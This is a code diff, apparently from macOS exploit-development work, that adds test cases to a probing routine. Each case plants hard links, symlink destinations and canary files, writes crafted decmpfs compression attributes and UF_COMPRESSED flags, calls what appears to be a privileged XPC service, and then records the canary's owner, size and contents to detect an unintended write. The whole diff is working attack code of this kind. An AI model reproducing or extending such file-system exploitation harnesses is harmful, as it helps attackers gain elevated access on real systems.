@@ -2446,20 +2446,26 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                                 unlink(ufDst.fileSystemRepresentation);
                                                 unlink(ufCanary.fileSystemRepresentation);
                                             }
-                                            // v5.0.116-117: st_nlink=2 + UF_COMPRESSED (both non-empty & 0B data fork) + valid type-3 decmpfs + nodst baseline + symlink dst_XXXXXX
+                                            // v5.0.116-118: st_nlink=2 + UF_COMPRESSED + nodst/same-dir/t4/decmpfs variants
                                             {
-                                                struct { const char *tag; BOOL useZlib; BOOL symDst; BOOL truncZero; BOOL preLinkDst; } n2uCases[5] = {
-                                                    { "n2uf", NO, NO, NO, YES },
-                                                    { "n2z3", YES, NO, NO, YES },
-                                                    { "n2sym", YES, YES, NO, YES },
-                                                    { "n2uf0", YES, NO, YES, YES },
-                                                    { "n2nodst", YES, NO, YES, NO }
+                                                struct { const char *tag; BOOL useZlib; BOOL symDst; BOOL truncZero; BOOL preLinkDst; BOOL sameDirCan; BOOL noDecmp; BOOL useT4; } n2uCases[9] = {
+                                                    { "n2uf", NO, NO, NO, YES, NO, NO, NO },
+                                                    { "n2z3", YES, NO, NO, YES, NO, NO, NO },
+                                                    { "n2sym", YES, YES, NO, YES, NO, NO, NO },
+                                                    { "n2uf0", YES, NO, YES, YES, NO, NO, NO },
+                                                    { "n2nodst", YES, NO, YES, NO, NO, NO, NO },
+                                                    { "n2uf_stg", YES, NO, YES, YES, YES, NO, NO },
+                                                    { "n2dc_nodst", NO, NO, NO, NO, NO, NO, NO },
+                                                    { "n2_nodst", NO, NO, NO, NO, NO, YES, NO },
+                                                    { "n2t4_nodst", YES, NO, YES, NO, NO, NO, YES }
                                                 };
-                                                for (int ci = 0; ci < 5; ci++) {
+                                                for (int ci = 0; ci < 9; ci++) {
                                                     NSString *uSrc = [liveStgPfx stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_%s_src.txt", n2uCases[ci].tag]];
                                                     NSString *uAli = [liveStgPfx stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_%s_ali.txt", n2uCases[ci].tag]];
                                                     NSString *uDst = [uSrc stringByAppendingString:@"_XXXXXX"];
-                                                    NSString *uCan = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_%s_can_%d.txt", n2uCases[ci].tag, getpid()]];
+                                                    NSString *uCan = n2uCases[ci].sameDirCan
+                                                        ? [liveStgPfx stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_%s_can.txt", n2uCases[ci].tag]]
+                                                        : [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_%s_can_%d.txt", n2uCases[ci].tag, getpid()]];
                                                     [@"N2UF_DISK_ORIG" writeToFile:uSrc atomically:YES encoding:NSUTF8StringEncoding error:nil];
                                                     if (n2uCases[ci].truncZero) {
                                                         truncate(uSrc.fileSystemRepresentation, 0);
@@ -2475,21 +2481,32 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                                             : link(uCan.fileSystemRepresentation, uDst.fileSystemRepresentation);
                                                     }
                                                     int xaRc = -1, chfRc = -1;
-                                                    if (!n2uCases[ci].useZlib) {
-                                                        static const uint8_t decRaw[36] = {
-                                                            'f','p','m','c', 0x03,0x00,0x00,0x00, 0x13,0x00,0x00,0x00, 0x00,0x00,0x00,0x00,
-                                                            0xff,'N','2','U','F','_','D','E','C','M','P','_','V','1','1','6','_','O','K','!'
-                                                        };
-                                                        xaRc = setxattr(uSrc.fileSystemRepresentation, "com.apple.decmpfs", decRaw, sizeof(decRaw), 0, 0);
-                                                    } else {
-                                                        static const uint8_t decZlib[40] = {
-                                                            'f','p','m','c', 0x03,0x00,0x00,0x00, 0x10,0x00,0x00,0x00, 0x00,0x00,0x00,0x00,
-                                                            0x78,0xda,0xf3,0x33,0x8a,0x32,0x8e,0x77,0x71,0x75,0xf6,0x0d,0x88,0xf7,0xf7,0x36,
-                                                            0x34,0x34,0x03,0x00,0x26,0x82,0x04,0x67
-                                                        };
-                                                        xaRc = setxattr(uSrc.fileSystemRepresentation, "com.apple.decmpfs", decZlib, sizeof(decZlib), 0, 0);
+                                                    if (!n2uCases[ci].noDecmp) {
+                                                        if (n2uCases[ci].useT4) {
+                                                            static const uint8_t decT4[16] = {
+                                                                'f','p','m','c', 0x04,0x00,0x00,0x00, 0x10,0x00,0x00,0x00, 0x00,0x00,0x00,0x00
+                                                            };
+                                                            static const uint8_t rsrcT4[16] = { 0 };
+                                                            xaRc = setxattr(uSrc.fileSystemRepresentation, "com.apple.decmpfs", decT4, sizeof(decT4), 0, 0);
+                                                            setxattr(uSrc.fileSystemRepresentation, "com.apple.ResourceFork", rsrcT4, sizeof(rsrcT4), 0, 0);
+                                                            chfRc = chflags(uSrc.fileSystemRepresentation, UF_COMPRESSED);
+                                                        } else if (!n2uCases[ci].useZlib) {
+                                                            static const uint8_t decRaw[36] = {
+                                                                'f','p','m','c', 0x03,0x00,0x00,0x00, 0x13,0x00,0x00,0x00, 0x00,0x00,0x00,0x00,
+                                                                0xff,'N','2','U','F','_','D','E','C','M','P','_','V','1','1','6','_','O','K','!'
+                                                            };
+                                                            xaRc = setxattr(uSrc.fileSystemRepresentation, "com.apple.decmpfs", decRaw, sizeof(decRaw), 0, 0);
+                                                            if (n2uCases[ci].truncZero) chfRc = chflags(uSrc.fileSystemRepresentation, UF_COMPRESSED);
+                                                        } else {
+                                                            static const uint8_t decZlib[40] = {
+                                                                'f','p','m','c', 0x03,0x00,0x00,0x00, 0x10,0x00,0x00,0x00, 0x00,0x00,0x00,0x00,
+                                                                0x78,0xda,0xf3,0x33,0x8a,0x32,0x8e,0x77,0x71,0x75,0xf6,0x0d,0x88,0xf7,0xf7,0x36,
+                                                                0x34,0x34,0x03,0x00,0x26,0x82,0x04,0x67
+                                                            };
+                                                            xaRc = setxattr(uSrc.fileSystemRepresentation, "com.apple.decmpfs", decZlib, sizeof(decZlib), 0, 0);
+                                                            chfRc = chflags(uSrc.fileSystemRepresentation, UF_COMPRESSED);
+                                                        }
                                                     }
-                                                    chfRc = chflags(uSrc.fileSystemRepresentation, UF_COMPRESSED);
                                                     __block int uOk = 0; __block NSString *uErr = @"none"; __block NSString *uAddPath = @"nil";
                                                     int uFd = open(uSrc.fileSystemRepresentation, O_RDONLY);
                                                     if (uFd >= 0) {
@@ -2508,13 +2525,15 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                                         dispatch_semaphore_wait(uSem, dispatch_time(DISPATCH_TIME_NOW, 800 * NSEC_PER_MSEC));
                                                         [uFh closeFile];
                                                     }
-                                                    struct stat uSt = {0}, dstSt = {0};
+                                                    struct stat uSt = {0}, dstSt = {0}, addSt = {0};
                                                     stat(uCan.fileSystemRepresentation, &uSt);
                                                     int dstLs = lstat(uDst.fileSystemRepresentation, &dstSt);
+                                                    int addLs = (![uAddPath isEqualToString:@"nil"]) ? lstat(uAddPath.fileSystemRepresentation, &addSt) : -1;
                                                     NSString *uBody = [NSString stringWithContentsOfFile:uCan encoding:NSUTF8StringEncoding error:nil];
-                                                    [cfWriteHits addObject:[NSString stringWithFormat:@"%s=(a=%d,d=%d,xa=%d,cf=%d,ok=%d,e=%@,uid=%d,sz=%lld,nl=%u,dls=%d,add=%@,b=%@)",
+                                                    [cfWriteHits addObject:[NSString stringWithFormat:@"%s=(a=%d,d=%d,xa=%d,cf=%d,ok=%d,e=%@,uid=%d,sz=%lld,nl=%u,dls=%d,als=%d:%lld:0x%x,add=%@,b=%@)",
                                                                             n2uCases[ci].tag, aliRc, dstRc, xaRc, chfRc, uOk, uErr,
-                                                                            (int)uSt.st_uid, (long long)uSt.st_size, (unsigned)uSt.st_nlink, dstLs, uAddPath, uBody ?: @"nil"]];
+                                                                            (int)uSt.st_uid, (long long)uSt.st_size, (unsigned)uSt.st_nlink, dstLs,
+                                                                            addLs, (long long)addSt.st_size, (unsigned)addSt.st_flags, uAddPath, uBody ?: @"nil"]];
                                                     chflags(uSrc.fileSystemRepresentation, 0);
                                                     unlink(uSrc.fileSystemRepresentation);
                                                     unlink(uAli.fileSystemRepresentation);
